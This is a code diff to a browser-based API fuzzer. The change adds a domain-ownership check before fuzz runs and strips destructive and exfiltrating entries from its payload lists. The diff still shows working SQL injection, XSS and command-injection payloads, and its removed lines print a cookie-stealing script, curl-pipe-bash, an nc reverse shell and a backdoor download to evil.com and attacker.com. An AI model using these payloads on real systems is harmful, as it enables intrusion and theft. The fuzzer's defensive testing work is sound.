@@ -1,4 +1,5 @@
 import { esc } from '/js/shared.js';
+import { checkTarget, ownershipPanel } from '/js/core/ownership-client.js?v=20261204a';
 
 const AF_PAYLOADS = {
   sqli: {
@@ -10,7 +11,6 @@ const AF_PAYLOADS = {
       "') OR ('1'='1' --", "1' ORDER BY 1--", "1' ORDER BY 10--",
       "' UNION SELECT NULL--", "' UNION SELECT NULL,NULL--", "' UNION SELECT NULL,NULL,NULL--",
       "' UNION SELECT 1,2,3--", "' UNION ALL SELECT 1,@@version--",
-      "1; DROP TABLE users--", "1'; DROP TABLE users--",
       "' AND 1=1--", "' AND 1=2--", "' AND SUBSTRING(@@version,1,1)='5'",
       "admin'--", "admin' #", "admin'/*",
       "' HAVING 1=1--", "' GROUP BY columnnames HAVING 1=1--",
@@ -18,14 +18,13 @@ const AF_PAYLOADS = {
       "' OR EXISTS(SELECT * FROM users WHERE username='admin')--",
       "1; WAITFOR DELAY '0:0:5'--", "1' AND SLEEP(5)--",
       "' AND BENCHMARK(10000000,SHA1('test'))--",
-      "'; EXEC xp_cmdshell('dir')--", "1' AND extractvalue(1,concat(0x7e,version()))--",
+      "1' AND extractvalue(1,concat(0x7e,version()))--",
       "' AND updatexml(1,concat(0x7e,version()),1)--",
       "1' RLIKE (SELECT IF(1=1,0x41,0x00))--",
       "' OR '1'='1' LIMIT 1--", "' UNION SELECT username,password FROM users--",
       "1' AND ASCII(SUBSTRING((SELECT database()),1,1))>64--",
       "' OR ''='", "' OR 'x'='x", "1 OR 1=1", "1' OR '1'='1",
       "' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--",
-      "'; INSERT INTO users VALUES('hacker','hacked')--",
       "1' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--",
       "' UNION SELECT LOAD_FILE('/etc/passwd')--",
       "' UNION SELECT NULL,NULL INTO OUTFILE '/tmp/test'--",
@@ -46,7 +45,6 @@ const AF_PAYLOADS = {
       "<iframe src=\"javascript:alert(1)\">", "<a href=\"javascript:alert(1)\">click</a>",
       "javascript:alert(1)", "'-alert(1)-'", "\"-alert(1)-\"",
       "<img src=\"x\" onerror=\"alert(document.cookie)\">",
-      "<script>document.location='http://evil.com/?c='+document.cookie</script>",
       "<div style=\"background:url(javascript:alert(1))\">",
       "{{constructor.constructor('alert(1)')()}}", "${alert(1)}",
       "<math><mtext><table><mglyph><style><!--</style><img src=x onerror=alert(1)>",
@@ -89,9 +87,6 @@ const AF_PAYLOADS = {
       "; ping -c 3 127.0.0.1", "| ping -c 3 127.0.0.1",
       "; sleep 5", "| sleep 5", "&& sleep 5",
       "$(sleep 5)", "`sleep 5`",
-      "; curl http://evil.com/shell.sh | bash",
-      "| nc -e /bin/sh attacker.com 4444",
-      "; wget http://evil.com/backdoor -O /tmp/backdoor && chmod +x /tmp/backdoor",
       "%0a id", "%0d%0a id", "\\n id",
       "a]]; id", "a`id`b", "a$(id)b",
       ";{ls,/}", "$({ls,/})"
@@ -265,7 +260,7 @@ export function renderAPIFuzzer(container) {
       <div class="af-wrap">
         <div class="pg-head"><div>
           <h1 class="pg-h1">API Fuzzer</h1>
-          <p class="muted pg-sub">Build HTTP requests and send payload lists from your browser, flagging responses that differ from a baseline.</p>
+          <p class="muted pg-sub">Build HTTP requests and send payload lists from your browser, flagging responses that differ from a baseline. Fuzz runs work on your own computer or a domain you have proven you own.</p>
         </div></div>
         <div class="af-tabs seg">
           ${tabs.map(t => `<button class="af-tab${state.tab === t.id ? ' on' : ''}" data-tab="${t.id}">${t.label}</button>`).join('')}
@@ -407,6 +402,7 @@ export function renderAPIFuzzer(container) {
         </div>
         <div style="font-size:12px;color:var(--mut);margin-top:8px">Sends real requests from your browser (capped at 50, 250ms apart). Cross-origin targets may be blocked by CORS or this site’s security policy — those rows are marked "blocked", never guessed.</div>
         ${state.manualError ? `<div style="font-size:12px;color:var(--bad);margin-top:8px">${esc(state.manualError)}</div>` : ''}
+        <div id="af-own"></div>
         ${state.fuzzRunning ? `<div class="af-progress"><div class="af-progress-bar" id="af-fuzz-progress"></div></div><div id="af-fuzz-status" style="font-size:12px;color:var(--mut);text-align:center"></div>` : ''}
       </div>
 
@@ -599,6 +595,8 @@ export function renderAPIFuzzer(container) {
       if (fuzzCat) fuzzCat.onchange = () => { state.fuzzCategory = fuzzCat.value; render(); };
       const fuzzMethod = $('#af-fuzz-method');
       if (fuzzMethod) fuzzMethod.onchange = () => { state.method = fuzzMethod.value; };
+      const ownEl = $('#af-own');
+      if (ownEl && state.ownBlock) ownershipPanel(ownEl, state.ownBlock, () => { state.ownBlock = null; startFuzzing(); });
       const startBtn = $('#af-start-fuzz');
       if (startBtn) startBtn.onclick = () => {
         if (state.fuzzRunning) {
@@ -750,6 +748,12 @@ export function renderAPIFuzzer(container) {
       render();
       return;
     }
+
+    // A fuzz run sends up to FUZZ_MAX requests, so the target must be the user's own computer
+    // or a domain they have proven they own (worker/ownership.js).
+    const own = await checkTarget(state.url);
+    state.ownBlock = own.allow ? null : own;
+    if (!own.allow) { state.manualError = null; state.tab = 'fuzzer'; render(); return; }
 
     state.manualError = null;
     state.fuzzRunning = true;
